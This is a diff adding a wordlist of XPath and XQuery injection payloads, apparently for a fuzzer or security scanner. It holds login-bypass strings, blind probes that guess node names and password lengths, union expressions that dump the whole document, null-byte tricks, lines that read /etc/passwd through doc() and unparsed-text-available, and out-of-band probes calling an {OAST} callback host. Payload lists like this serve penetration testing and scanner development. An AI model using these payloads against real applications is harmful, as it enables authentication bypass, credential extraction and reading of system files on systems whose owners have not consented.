@@ -1,0 +1,66 @@
+'
+"
+'"
+']
+"]
+')]
+'))]
+' or '1'='1
+' or '1'='2
+" or "1"="1
+" or "1"="2
+' or 1=1 or 'a'='a
+' or 1=1 or ''='
+" or 1=1 or ""="
+' and '1'='1
+' and '1'='2
+1 or 1=1
+1 and 1=1
+1 and 1=2
+' or true() or '
+' or true() and ''='
+' and false() and ''='
+" or true() or "
+'or'1'='1
+x' or 1=1 or 'x'='y
+x' or name()='username' or 'x'='y
+' or count(/*)=1 or '
+' or count(/*)=0 or '
+' or string-length(name(/*[1]))>0 or '
+' or substring(name(/*[1]),1,1)='a' or '
+' or position()=1 or '
+' or contains(name(),'a') or '
+' or starts-with(name(/*[1]),'a') or '
+' or count(//*)>0 or '
+' or count(//user)>0 or '
+' or //user[1] or '
+admin' or '1'='1
+admin' or '1'='1' or 'a'='a
+admin']%00
+admin' or 1=1]%00
+'] | //* | //*['
+'] | //user/* | //user['
+') or ('1'='1
+') or true() or ('
+")] | //* | //*[("
+' | //* | '
+| //*
+| //text()
+//*
+/*
+*
+*[1]
+..
+'] | /*[1] | a['
+'and count(/*)=1 and '1'='1
+' and string-length(//user[1]/password)>0 and '1'='1
+'+or+'1'='1
+%27%20or%20%271%27=%271
+%27%20or%20%271%27=%272
+' or doc('http://{OAST}/') or '
+' or doc-available('http://{OAST}/') or '
+' or unparsed-text-available('/etc/passwd') or '
+'] | doc('file:///etc/passwd') | a['
+' or system-property('xsl:vendor')='a' or '
+' or 1 div 0 or '
+'*1*'
